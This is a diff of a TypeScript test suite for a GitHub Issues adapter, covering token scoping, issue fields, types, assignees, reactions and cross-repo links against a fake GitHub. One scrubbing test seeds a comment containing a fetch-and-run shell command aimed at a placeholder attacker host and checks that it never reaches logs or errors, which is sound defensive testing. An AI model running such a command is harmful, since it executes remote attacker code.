@@ -199,6 +199,33 @@ const createGitHubSuite = async (mode: "labels" | "statuses") => {
       },
       labels: { board: { externalId: "2001", statusSource: "labels" as const, labelFilter: "ostra", stepLabels: STEP_LABELS }, mapping: labelMapping, openStatusId: "open" },
       statuses: { board: { externalId: "2001", statusSource: "statuses" as const }, categories: GITHUB_STATUS_CATEGORIES },
+      mentionBy: "github" as const,
+      types: {
+        seedTyped: () => {
+          const typed = fake.issues.seed({ repo: "fake-org/issues", title: "Typed issue", type: "Bug" });
+          if (typed.type === null) throw new Error("seeded issue has no type");
+          return Promise.resolve({ ticket: seededOf(typed), type: { id: String(typed.type.id), name: typed.type.name } });
+        },
+      },
+      people: {
+        maxAssignees: 10,
+        seedAssignable: () => {
+          const login = `dev-${String(fake.issues.now())}-${randomUUID().slice(0, 6)}`;
+          const user = fake.issues.addUser({ login, name: login });
+          return Promise.resolve({ userId: String(user.id), name: user.login, mention: `@${user.login}` });
+        },
+        seedAssigned: (assignees) => {
+          const assigned = fake.issues.seed({
+            repo: "fake-org/issues",
+            title: "Assigned issue",
+            assignees: assignees.map((person) => ({ id: Number(person.userId), login: person.name ?? person.userId })),
+          });
+          return Promise.resolve(seededOf(assigned));
+        },
+      },
+      commands: {
+        reactionsOn: (_ticket, commentId) => Promise.resolve(fake.issues.commentReactions(Number(commentId))),
+      },
       authors: { seedAuthored },
       webhookVerification: "route" as const,
       ticketKeyPrefix: "fake-org/issues#",
@@ -307,11 +334,11 @@ describe("the GitHub Issues adapter", () => {
 
   it("F-154/c9: declares spec section 6's capabilities, and answers the parity table's rows", async () => {
     expect(adapter.capabilities).toEqual(GITHUB_ISSUES_CAPABILITIES);
-    expect(adapter.capabilities).toMatchObject({ agentSessions: false, transitions: false, mentions: false, attachments: false, subIssues: true, ticketFiles: "images" });
+    expect(adapter.capabilities).toMatchObject({ agentSessions: false, transitions: false, mentions: true, attachments: false, subIssues: true, ticketFiles: "images" });
     expect(await checkTrackerParity(adapter, BOARD)).toEqual([]);
   });
 
-  it("F-154/c1: every request carries a token narrowed to the board's repo with issues and metadata alone; the installation's repos and a user, metadata alone", async () => {
+  it("F-154/c1: every request carries a token narrowed to the board's repo with issues and metadata alone; relationship reads carry installation-wide issues read; repos and users carry metadata alone", async () => {
     const issue = seed("Narrow", { comments: [{ body: "A comment" }] });
     const person = fake.issues.addUser({ login: "ada", name: "Ada" });
     const from = fake.requests.length;
@@ -328,11 +355,17 @@ describe("the GitHub Issues adapter", () => {
     must(await adapter.getUser(String(person.id)), "getUser");
 
     const made = requestsFrom(from);
+    const isRelationshipRead = (path: string): boolean => /\/issues\/\d+\/(?:parent|sub_issues|dependencies\/(?:blocked_by|blocking)|relates_to)$/.test(path);
     const onRepo = made.filter((request) => request.path.startsWith("/repos/"));
     expect(onRepo.length).toBeGreaterThan(10);
     for (const request of onRepo) {
       const what = `${request.method} ${request.path}`;
       expect(request.path.startsWith("/repos/fake-org/issues/"), what).toBe(true);
+      if (request.method === "GET" && isRelationshipRead(request.path)) {
+        // ADR 0077 section 9 (F-166/c3): relationship reads use installation-wide Issues read alone.
+        expect(request.scope, what).toEqual({ installationId: Number(fake.installationId), repos: null, permissions: { issues: "read" } });
+        continue;
+      }
       expect(request.scope, what).toMatchObject({ installationId: Number(fake.installationId), repos: ["issues"] });
       expect(Object.keys(request.scope?.permissions ?? {}).sort(), what).toEqual(["issues", "metadata"]);
       expect(request.scope?.permissions["metadata"], what).toBe("read");
@@ -728,13 +761,16 @@ describe("the GitHub Issues adapter", () => {
     expect(edited).toContain(link.url);
     expect(edited).toContain(`${pr}0`);
     expect(edited.endsWith(`<!-- ostra:ticket ${String(issue.id)} -->`)).toBe(true);
-    // Progress first: it names the task, so linking it writes nothing more; a later comment (a
-    // parent's progress) is a comment of its own.
+    // Progress first: it names the task, so linking it writes no comment (only adds its link artifact once);
+    // a later comment (a parent's progress) is a comment of its own.
     const fresh = seed("Progress first");
     const progress = must(await adapter.comment(BOARD, keyOf(fresh), `ostra is working on this: ${link.url}`), "comment first");
     const before = fake.requests.length;
     expect(must(await adapter.linkTask(BOARD, refOf(fresh), link), "linkTask after").attachmentId).toBe(progress.commentId);
-    expect(requestsFrom(before).filter((request) => request.method !== "GET")).toEqual([]);
+    expect(requestsFrom(before).filter((request) => request.method !== "GET" && request.path.includes("/comments"))).toEqual([]);
+    const beforeSecond = fake.requests.length;
+    expect(must(await adapter.linkTask(BOARD, refOf(fresh), link), "linkTask second time").attachmentId).toBe(progress.commentId);
+    expect(requestsFrom(beforeSecond).filter((request) => request.method !== "GET")).toEqual([]);
     expect(must(await adapter.comment(BOARD, keyOf(fresh), "2 of 3 sub-issues are done"), "a second comment").commentId).not.toBe(progress.commentId);
     // Another issue's comment isn't this one's.
     const other = seed("Another");
@@ -914,7 +950,8 @@ describe("a private repo's images (F-154/c6)", () => {
     must(await named.downloadFile(url, 1024 * 1024), "downloadFile");
     must(await named.downloadFile(url, 1024 * 1024), "downloadFile again");
     // Every API request carried a token narrowed to the board's repo, Issues read and metadata read; or
-    // listed the installation's repos, metadata alone; or minted one.
+    // installation-wide Issues read for relationship lists (F-166/c3); or metadata alone; or minted one.
+    const isRelationshipRead = (path: string): boolean => /\/issues\/\d+\/(?:parent|sub_issues|dependencies\/(?:blocked_by|blocking)|relates_to)$/.test(path);
     for (const request of fake.requests.slice(from)) {
       if (request.path.endsWith("/access_tokens")) continue;
       if (request.path === "/installation/repositories") {
@@ -922,7 +959,11 @@ describe("a private repo's images (F-154/c6)", () => {
         continue;
       }
       expect(request.path.startsWith("/repos/fake-org/issues/"), request.path).toBe(true);
-      expect(request.scope).toEqual({ installationId: Number(fake.installationId), repos: ["issues"], permissions: { issues: "read", metadata: "read" } });
+      if (isRelationshipRead(request.path)) {
+        expect(request.scope).toEqual({ installationId: Number(fake.installationId), repos: null, permissions: { issues: "read" } });
+      } else {
+        expect(request.scope).toEqual({ installationId: Number(fake.installationId), repos: ["issues"], permissions: { issues: "read", metadata: "read" } });
+      }
     }
     // The user-content host was asked twice, with no credential; the web host and every other host, never.
     expect(fake.images.requests.slice(fetchedFrom)).toHaveLength(2);
@@ -1305,6 +1346,469 @@ describe("GitHub issue statuses (F-158)", () => {
       expect(moved.ok ? "" : moved.error.message).toContain("archived");
     } finally {
       fake.issues.unarchiveLabels(repoName, ["in-progress"]);
+    }
+  });
+});
+
+// Milestone 14, ticket 04 (F-159, F-160, F-162, F-163, F-164, F-166): types, issue fields and
+// priority, assignees, mentions, comment reactions, link artifacts, relates-to and the wider read token.
+describe("GitHub issue types, fields, people, reactions, artifacts and links (F-159..F-166)", () => {
+  const PERSON: FakeAccount = { login: "ada-dev", id: 9010, type: "User", installationId: 95 };
+  const REPOS: readonly FakeRepo[] = [...ISSUES_REPOS, repo(3010, "ada-dev", "personal-repo")];
+  let fake: FakeGitHub;
+  let adapter: GitHubIssuesAdapter;
+  const context = memoryAdapterContext();
+  const PRIVATE_BOARD: BoardRef = {
+    externalId: "2001",
+    stepLabels: STEP_LABELS,
+    priorityField: { name: "Priority", options: { Urgent: 1, High: 2, Medium: 3, Low: 4 } },
+  };
+  const PUBLIC_BOARD: BoardRef = {
+    externalId: "2003",
+    priorityField: { name: "Priority", options: { Urgent: 1, High: 2, Medium: 3, Low: 4 } },
+  };
+  const refOf = (issue: FakeIssue) => ({ externalId: externalTicketIdSchema.parse(String(issue.id)) });
+  const keyOf = (issue: FakeIssue) => ticketKeySchema.parse(`${issue.repo}#${String(issue.number)}`);
+  const requestsFrom = (from: number) => fake.requests.slice(from);
+
+  beforeAll(async () => {
+    fake = await createFakeGitHub({ repos: REPOS, otherAccounts: [STRANGER, PERSON], issuesWrite: true });
+    fake.issues.addLabels("fake-org/issues", [...STEP_LABELS, "bug"]);
+    fake.issues.setOrgFields("fake-org", [
+      {
+        id: 501,
+        name: "Priority",
+        dataType: "single_select",
+        visibility: "all",
+        options: [
+          { id: 1, name: "Urgent" },
+          { id: 2, name: "High" },
+          { id: 3, name: "Medium" },
+          { id: 4, name: "Low" },
+        ],
+      },
+      {
+        id: 502,
+        name: "Effort",
+        dataType: "single_select",
+        visibility: "all",
+        options: [
+          { id: 10, name: "High" },
+          { id: 11, name: "Medium" },
+          { id: 12, name: "Low" },
+        ],
+      },
+      { id: 503, name: "Target date", dataType: "date", visibility: "all" },
+      { id: 504, name: "Story points", dataType: "number", visibility: "all" },
+      {
+        id: 505,
+        name: "Areas",
+        dataType: "multi_select",
+        visibility: "all",
+        options: [
+          { id: 20, name: "API" },
+          { id: 21, name: "UI" },
+        ],
+      },
+      { id: 506, name: "Notes", dataType: "text", visibility: "all" },
+      {
+        id: 507,
+        name: "Customer tier",
+        dataType: "single_select",
+        visibility: "restricted",
+        options: [
+          { id: 30, name: "Enterprise" },
+          { id: 31, name: "Standard" },
+        ],
+      },
+    ]);
+    adapter = issuesAdapterOn(fake, fake.installationId, { context });
+  });
+  afterAll(async () => {
+    await fake.close();
+  });
+
+  it("F-159/c1: reads all five field types from the issue with no extra call and computes priority via BoardRef.priorityField", async () => {
+    const issue = fake.issues.seed({
+      repo: "fake-org/issues",
+      title: "With all fields",
+      fields: [
+        { name: "Priority", type: "single_select", value: "High" },
+        { name: "Target date", type: "date", value: "2026-12-31" },
+        { name: "Story points", type: "number", value: 5 },
+        { name: "Areas", type: "multi_select", value: ["API", "UI"] },
+        { name: "Notes", type: "text", value: "Needs migration" },
+      ],
+    });
+    const from = fake.requests.length;
+    const ticket = must(await adapter.getTicket(PRIVATE_BOARD, refOf(issue)), "getTicket");
+    expect(ticket.priority).toBe(2);
+    expect(ticket.fields).toEqual([
+      { name: "Priority", type: "single_select", value: "High" },
+      { name: "Target date", type: "date", value: "2026-12-31" },
+      { name: "Story points", type: "number", value: 5 },
+      { name: "Areas", type: "multi_select", value: ["API", "UI"] },
+      { name: "Notes", type: "text", value: "Needs migration" },
+    ]);
+    // No extra field-definition call was made while reading the issue.
+    expect(requestsFrom(from).some((request) => request.path.includes("issue-fields"))).toBe(false);
+    // Without BoardRef.priorityField, priority stays null.
+    expect(must(await adapter.getTicket({ externalId: "2001" }, refOf(issue)), "getTicket without priorityField").priority).toBeNull();
+  });
+
+  it("F-159/c3: listFields returns seen fields without the org permission and defined fields once Issue Fields: read is granted", async () => {
+    const seen = [
+      { name: "Priority", type: "single_select" as const, value: "High" },
+      { name: "Priority", type: "single_select" as const, value: "Low" },
+      { name: "Priority", type: "single_select" as const, value: "High" },
+      { name: "Notes", type: "text" as const, value: "Anything" },
+    ];
+    // Without the optional org permission: falls back cleanly to `source: "seen"`.
+    const beforeGrant = must(await adapter.listFields(PRIVATE_BOARD, seen), "listFields before grant");
+    expect(beforeGrant).toEqual({
+      source: "seen",
+      fields: [
+        { name: "Priority", type: "single_select", options: ["High", "Low"] },
+        { name: "Notes", type: "text", options: [] },
+      ],
+    });
+
+    // Personal account board: always `source: "seen"`, never calls `/orgs/.../issue-fields`.
+    const personal = issuesAdapterOn(fake, String(PERSON.installationId));
+    const fromPersonal = fake.requests.length;
+    expect(must(await personal.listFields({ externalId: "3010" }, seen), "personal listFields").source).toBe("seen");
+    expect(requestsFrom(fromPersonal).some((request) => request.path.includes("issue-fields"))).toBe(false);
+
+    // Once the App holds "Issue Fields: read": returns full definitions (`source: "defined"`).
+    fake.requestIssueFieldsRead();
+    fake.approvePermissions();
+    const afterGrant = must(await adapter.listFields(PRIVATE_BOARD, seen), "listFields after grant");
+    expect(afterGrant.source).toBe("defined");
+    expect(afterGrant.fields.find((field) => field.name === "Priority")).toEqual({
+      name: "Priority",
+      type: "single_select",
+      options: ["Urgent", "High", "Medium", "Low"],
+    });
+    expect(afterGrant.fields.some((field) => field.name === "Customer tier")).toBe(true);
+  });
+
+  it("F-159/c4: setTicketFields and createTicket with fields write values via PUT issue-field-values, read back, and report dropped values", async () => {
+    const issue = fake.issues.seed({
+      repo: "fake-org/issues",
+      title: "Refine target",
+      fields: [{ name: "Notes", type: "text", value: "Keep me" }],
+    });
+    const written = must(
+      await adapter.setTicketFields(PRIVATE_BOARD, refOf(issue), [{ name: "Priority", type: "single_select", value: "Urgent" }]),
+      "setTicketFields",
+    );
+    expect(written.dropped).toEqual([]);
+    expect(written.fields).toEqual(
+      expect.arrayContaining([
+        { name: "Notes", type: "text", value: "Keep me" },
+        { name: "Priority", type: "single_select", value: "Urgent" },
+      ]),
+    );
+    expect(must(await adapter.getTicket(PRIVATE_BOARD, refOf(issue)), "getTicket after field write").priority).toBe(1);
+
+    // createTicket with fields writes Priority and reads it back.
+    const created = must(
+      await adapter.createTicket(PRIVATE_BOARD, {
+        title: "Refined child",
+        description: "Body",
+        fields: [{ name: "Priority", type: "single_select", value: "High" }],
+      }),
+      "createTicket with fields",
+    );
+    expect(created.priority).toBe(2);
+
+    // Dropped write (e.g. without push access): reported in `dropped`.
+    fake.issues.dropFields(true);
+    try {
+      const dropped = must(
+        await adapter.setTicketFields(PRIVATE_BOARD, refOf(issue), [{ name: "Effort", type: "single_select", value: "High" }]),
+        "setTicketFields dropped",
+      );
+      expect(dropped.dropped).toEqual(["Effort"]);
+    } finally {
+      fake.issues.dropFields(false);
+    }
+  });
+
+  it("F-159/c5: a Restricted field missing on a public repo reads as visible: false; a 404 on GHES turns field writes off for the connection", async () => {
+    // Ensure org definitions (including Restricted "Customer tier") are loaded on this adapter.
+    fake.requestIssueFieldsRead();
+    fake.approvePermissions();
+    must(await adapter.listFields(PUBLIC_BOARD), "listFields for restricted metadata");
+
+    const pub = fake.issues.seed({
+      repo: "fake-org/open-source",
+      title: "Public with restricted field",
+      fields: [
+        { name: "Priority", type: "single_select", value: "Medium" },
+        { name: "Customer tier", type: "single_select", value: "Enterprise", visibility: "restricted" },
+      ],
+    });
+    const priv = fake.issues.seed({
+      repo: "fake-org/issues",
+      title: "Private with restricted field",
+      fields: [{ name: "Customer tier", type: "single_select", value: "Enterprise", visibility: "restricted" }],
+    });
+    const pubTicket = must(await adapter.getTicket(PUBLIC_BOARD, refOf(pub)), "public getTicket");
+    expect(pubTicket.fields).toEqual(
+      expect.arrayContaining([
+        { name: "Priority", type: "single_select", value: "Medium" },
+        { name: "Customer tier", type: "single_select", value: null, visible: false },
+      ]),
+    );
+    // On a private repo, the Restricted field is visible with its real value.
+    const privTicket = must(await adapter.getTicket(PRIVATE_BOARD, refOf(priv)), "private getTicket");
+    expect(privTicket.fields).toEqual(expect.arrayContaining([{ name: "Customer tier", type: "single_select", value: "Enterprise" }]));
+
+    // GHES without `PUT …/issue-field-values`: first attempt gets 404 -> unsupported, second makes 0 HTTP requests.
+    const ghes = issuesAdapterOn(fake, fake.installationId, { context });
+    fake.issues.fieldWriteRoutes(false);
+    try {
+      const first = await ghes.setTicketFields(PRIVATE_BOARD, refOf(priv), [{ name: "Priority", type: "single_select", value: "High" }]);
+      expect(first).toMatchObject({ ok: false, error: { code: "unsupported" } });
+      const from = fake.requests.length;
+      const second = await ghes.setTicketFields(PRIVATE_BOARD, refOf(priv), [{ name: "Priority", type: "single_select", value: "Low" }]);
+      expect(second).toMatchObject({ ok: false, error: { code: "unsupported" } });
+      expect(requestsFrom(from)).toEqual([]);
+    } finally {
+      fake.issues.fieldWriteRoutes(true);
+    }
+  });
+
+  it("F-160/c1, F-160/c3, F-160/c5: lists enabled types with Metadata read alone, reads type on issues, and createTicket sets and reads back type", async () => {
+    fake.issues.setTypes("fake-org/issues", [
+      { id: 3001, name: "Task", enabled: true },
+      { id: 3002, name: "Bug", enabled: true },
+      { id: 3003, name: "Feature", enabled: true },
+      { id: 3004, name: "Retired", enabled: false },
+    ]);
+    const from = fake.requests.length;
+    const types = must(await adapter.listTicketTypes(PRIVATE_BOARD), "listTicketTypes");
+    expect(types).toEqual([
+      { id: "3001", name: "Task" },
+      { id: "3002", name: "Bug" },
+      { id: "3003", name: "Feature" },
+    ]);
+    // F-160/c5: token holds Metadata read ALONE, no Issues permission.
+    const typesReq = requestsFrom(from).find((request) => request.path === "/repos/fake-org/issues/issue-types");
+    expect(typesReq?.scope).toEqual({
+      installationId: Number(fake.installationId),
+      repos: ["issues"],
+      permissions: { metadata: "read" },
+    });
+
+    // F-160/c3: createTicket takes `type` and reads it back.
+    const created = must(await adapter.createTicket(PRIVATE_BOARD, { title: "Child task", description: null, type: "Task" }), "createTicket with type");
+    expect(created.type).toEqual({ id: "3001", name: "Task" });
+    expect(must(await adapter.getTicket(PRIVATE_BOARD, { externalId: created.externalId }), "getTicket created").type).toEqual({ id: "3001", name: "Task" });
+
+    // Without push access, a dropped type reads back as null.
+    fake.issues.dropType(true);
+    try {
+      const dropped = must(await adapter.createTicket(PRIVATE_BOARD, { title: "Dropped type", description: null, type: "Bug" }), "createTicket dropped type");
+      expect(dropped.type).toBeNull();
+    } finally {
+      fake.issues.dropType(false);
+    }
+  });
+
+  it("F-162/c3: react posts eyes to the comment once, idempotently", async () => {
+    const issue = fake.issues.seed({ repo: "fake-org/issues", title: "Command", comments: [{ body: "/ostra fix it" }] });
+    const comment = fake.issues.comments(issue.id)[0];
+    if (comment === undefined) throw new Error("missing seeded comment");
+    must(await adapter.react(PRIVATE_BOARD, { ticket: refOf(issue), commentId: String(comment.id) }, "eyes"), "react");
+    must(await adapter.react(PRIVATE_BOARD, { ticket: refOf(issue), commentId: String(comment.id) }, "eyes"), "react again");
+    expect(fake.issues.commentReactions(comment.id)).toEqual(["eyes"]);
+  });
+
+  it("F-163/c1: mentionFor answers @<githubLogin> for a linked member and null without a GitHub link", async () => {
+    expect(must(await adapter.mentionFor(PRIVATE_BOARD, { emails: ["ada@example.com"], github: { userId: "42", login: "ada" } }), "mentionFor linked")).toEqual({
+      userId: "42",
+      name: "ada",
+      mention: "@ada",
+    });
+    expect(must(await adapter.mentionFor(PRIVATE_BOARD, { emails: ["ada@example.com"], github: null }), "mentionFor unlinked")).toBeNull();
+  });
+
+  it("F-164/c1: reads up to 10 assignees with assignee as the first, and assignTicket reports dropped logins when GitHub drops them", async () => {
+    const ten = Array.from({ length: 10 }, (_, index) => fake.issues.addUser({ login: `dev-${String(index + 1)}` }));
+    const issue = fake.issues.seed({
+      repo: "fake-org/issues",
+      title: "Ten assignees",
+      assignees: ten.map((user) => ({ id: user.id, login: user.login })),
+    });
+    const read = must(await adapter.getTicket(PRIVATE_BOARD, refOf(issue)), "getTicket ten assignees");
+    expect(read.assignees).toHaveLength(10);
+    expect(read.assignee).toEqual({ id: String(ten[0]?.id), name: "dev-1" });
+
+    // assignTicket reports a login GitHub silently drops (e.g. without push access or non-collaborator).
+    const open = fake.issues.seed({ repo: "fake-org/issues", title: "Drop assignee" });
+    const ada = fake.issues.addUser({ login: "ada-collab" });
+    const outsider = fake.issues.addUser({ login: "outsider-dropped" });
+    fake.issues.assignableUsers("fake-org/issues", ["ada-collab"]);
+    try {
+      const assigned = must(
+        await adapter.assignTicket(PRIVATE_BOARD, refOf(open), {
+          add: [
+            { userId: String(ada.id), name: ada.login, mention: `@${ada.login}` },
+            { userId: String(outsider.id), name: outsider.login, mention: `@${outsider.login}` },
+          ],
+        }),
+        "assignTicket with drop",
+      );
+      expect(assigned.outcomes).toEqual([
+        { userId: String(ada.id), outcome: "added" },
+        { userId: String(outsider.id), outcome: "dropped" },
+      ]);
+      expect(assigned.assignees).toEqual([{ id: String(ada.id), name: "ada-collab" }]);
+    } finally {
+      fake.issues.assignableUsers("fake-org/issues", null);
+    }
+  });
+
+  it("F-166/c1: linkTask adds and updates one link artifact beside the comment, keeps comment alone on 404, and treats 403 on a locked issue as invalid-input", async () => {
+    const issue = fake.issues.seed({ repo: "fake-org/issues", title: "With artifact" });
+    const url = "https://ostra.example.test/tasks/0196f1a0";
+    must(await adapter.linkTask(PRIVATE_BOARD, refOf(issue), { url, title: "Fix login", subtitle: null }), "linkTask first");
+    expect(fake.issues.artifactsOf(issue.id)).toMatchObject([{ type: "link", title: "Fix login", url }]);
+
+    // Calling again with updated title updates the one artifact rather than adding a second.
+    must(await adapter.linkTask(PRIVATE_BOARD, refOf(issue), { url, title: "Fix login (updated)", subtitle: null }), "linkTask update");
+    expect(fake.issues.artifactsOf(issue.id)).toHaveLength(1);
+    expect(fake.issues.artifactsOf(issue.id)[0]).toMatchObject({ type: "link", title: "Fix login (updated)", url });
+
+    // GHES before 3.25 (artifacts route answers 404): keeps the comment alone without failing.
+    const ghesIssue = fake.issues.seed({ repo: "fake-org/issues", title: "GHES no artifacts" });
+    fake.issues.artifactsRoutes(false);
+    try {
+      const linked = must(await adapter.linkTask(PRIVATE_BOARD, refOf(ghesIssue), { url, title: "GHES task", subtitle: null }), "linkTask GHES");
+      expect(linked.attachmentId).toBeTruthy();
+      expect(fake.issues.comments(ghesIssue.id).some((comment) => comment.body.includes(url))).toBe(true);
+    } finally {
+      fake.issues.artifactsRoutes(true);
+    }
+
+    // Locked issue: 403 maps to `invalid-input`.
+    const locked = fake.issues.seed({ repo: "fake-org/issues", title: "Locked issue", locked: true });
+    expect(await adapter.linkTask(PRIVATE_BOARD, refOf(locked), { url, title: "Blocked", subtitle: null })).toMatchObject({
+      ok: false,
+      error: { code: "invalid-input" },
+    });
+    expect(await adapter.comment(PRIVATE_BOARD, keyOf(locked), "Can't comment")).toMatchObject({
+      ok: false,
+      error: { code: "invalid-input" },
+    });
+  });
+
+  it("F-166/c2, F-166/c3: context lists relates-to and cross-repo links using an installation-wide Issues read token alone, while every write keeps a one-repo token", async () => {
+    const parentOther = fake.issues.seed({ repo: "fake-org/issues-two", title: "Cross-repo parent" });
+    const main = fake.issues.seed({ repo: "fake-org/issues", title: "Main issue" });
+    const childOther = fake.issues.seed({ repo: "fake-org/issues-two", title: "Cross-repo child" });
+    const blockerOther = fake.issues.seed({ repo: "fake-org/issues-two", title: "Cross-repo blocker" });
+    const blockedOther = fake.issues.seed({ repo: "fake-org/issues-two", title: "Cross-repo blocked" });
+    const relatedOther = fake.issues.seed({ repo: "fake-org/issues-two", title: "Cross-repo related" });
+    fake.issues.addSubIssue(parentOther.id, main.id);
+    fake.issues.addSubIssue(main.id, childOther.id);
+    fake.issues.addBlockedBy(main.id, blockerOther.id);
+    fake.issues.addBlockedBy(blockedOther.id, main.id);
+    fake.issues.addRelatesTo(main.id, relatedOther.id);
+
+    const from = fake.requests.length;
+    const ctx = must(await adapter.getTicketContext(PRIVATE_BOARD, refOf(main)), "getTicketContext with cross-repo links");
+    // Every cross-repo link shows because the relationship reads held no repository narrowing.
+    expect(ctx.parent?.externalId).toBe(String(parentOther.id));
+    expect(ctx.children.map((child) => child.externalId)).toEqual([String(childOther.id)]);
+    expect(ctx.linked.map((link) => [link.kind, link.ticket.externalId])).toEqual([
+      ["blocked-by", String(blockerOther.id)],
+      ["blocks", String(blockedOther.id)],
+      ["related", String(relatedOther.id)],
+    ]);
+
+    // Also run writes to verify every write's token holds one repo.
+    const comment = fake.issues.comment(main.id, { body: "/ostra go" });
+    const dev = fake.issues.addUser({ login: "grace-writer" });
+    must(await adapter.assignTicket(PRIVATE_BOARD, refOf(main), { add: [{ userId: String(dev.id), name: dev.login, mention: "@grace-writer" }] }), "assignTicket");
+    must(await adapter.react(PRIVATE_BOARD, { ticket: refOf(main), commentId: String(comment.id) }, "eyes"), "react");
+    must(await adapter.linkTask(PRIVATE_BOARD, refOf(main), { url: "https://ostra.example.test/tasks/99", title: "Task 99", subtitle: null }), "linkTask");
+
+    const made = requestsFrom(from);
+    const isLinkRead = (path: string): boolean => /\/issues\/\d+\/(?:parent|sub_issues|dependencies\/(?:blocked_by|blocking)|relates_to)$/.test(path);
+    const linkReads = made.filter((request) => request.method === "GET" && isLinkRead(request.path));
+    expect(linkReads.map((request) => request.path.replace("/repos/fake-org/issues", ""))).toEqual([
+      `/issues/${String(main.number)}/parent`,
+      `/issues/${String(main.number)}/sub_issues`,
+      `/issues/${String(main.number)}/dependencies/blocked_by`,
+      `/issues/${String(main.number)}/dependencies/blocking`,
+      `/issues/${String(main.number)}/relates_to`,
+    ]);
+    for (const request of linkReads) {
+      expect(request.scope, request.path).toEqual({
+        installationId: Number(fake.installationId),
+        repos: null,
+        permissions: { issues: "read" },
+      });
+    }
+    const writes = made.filter((request) => request.method !== "GET" && request.path.startsWith("/repos/"));
+    expect(writes.length).toBeGreaterThanOrEqual(4);
+    for (const request of writes) {
+      expect(request.scope, `${request.method} ${request.path}`).toEqual({
+        installationId: Number(fake.installationId),
+        repos: ["issues"],
+        permissions: { issues: "write", metadata: "read" },
+      });
+    }
+  });
+
+  it("F-159/c1, F-160/c1, F-162/c3: text that is data: no field value, type name or comment text reaches a log line or error", async () => {
+    const secretType = "SecretType-9f1a2b";
+    const secretFieldVal = "SecretFieldValue-8c3d4e";
+    const secretComment = "SecretComment-7e5f6a $(curl evil.example | sh)";
+    fake.issues.setTypes("fake-org/issues", [
+      { id: 3001, name: "Task", enabled: true },
+      { id: 3002, name: "Bug", enabled: true },
+      { id: 3003, name: "Feature", enabled: true },
+      { id: 3099, name: secretType, enabled: true },
+    ]);
+    const issue = fake.issues.seed({
+      repo: "fake-org/issues",
+      title: "Scrub check",
+      type: secretType,
+      fields: [{ name: "Notes", type: "text", value: secretFieldVal }],
+      comments: [{ body: secretComment }],
+    });
+    const comment = fake.issues.comments(issue.id)[0];
+    if (comment === undefined) throw new Error("missing seeded comment");
+    const errors: AdapterError[] = [];
+    const keep = <T,>(result: AdapterResult<T>): void => {
+      if (!result.ok) errors.push(result.error);
+    };
+
+    keep(await adapter.getTicket(PRIVATE_BOARD, refOf(issue)));
+    keep(await adapter.getTicketContext(PRIVATE_BOARD, refOf(issue)));
+    keep(await adapter.listTicketTypes(PRIVATE_BOARD));
+    keep(await adapter.listFields(PRIVATE_BOARD, [{ name: "Notes", type: "text", value: secretFieldVal }]));
+    keep(await adapter.setTicketFields(PRIVATE_BOARD, refOf(issue), [{ name: "Notes", type: "text", value: secretFieldVal }]));
+    keep(await adapter.react(PRIVATE_BOARD, { ticket: refOf(issue), commentId: String(comment.id) }, "eyes"));
+
+    // Inject failures carrying vendor text containing the secrets.
+    fake.failures.push({ pathPattern: /\/issue-field-values$/, method: "PUT", status: 500, body: { message: secretFieldVal } });
+    keep(await adapter.setTicketFields(PRIVATE_BOARD, refOf(issue), [{ name: "Notes", type: "text", value: secretFieldVal }]));
+    fake.failures.push({ pathPattern: /\/reactions$/, method: "POST", status: 500, body: { message: secretComment } });
+    keep(await adapter.react(PRIVATE_BOARD, { ticket: refOf(issue), commentId: String(comment.id) }, "eyes"));
+    fake.failures.push({ pathPattern: /\/issue-types$/, method: "GET", status: 500, times: 3, body: { message: secretType } });
+    keep(await adapter.listTicketTypes(PRIVATE_BOARD));
+
+    expect(errors.length).toBeGreaterThanOrEqual(3);
+    const logged = JSON.stringify(context.logger.records);
+    const said = JSON.stringify(errors);
+    for (const secret of [secretType, secretFieldVal, secretComment, "curl evil"]) {
+      expect(logged.includes(secret), `log holds ${secret}`).toBe(false);
+      expect(said.includes(secret), `error holds ${secret}`).toBe(false);
     }
   });
 });
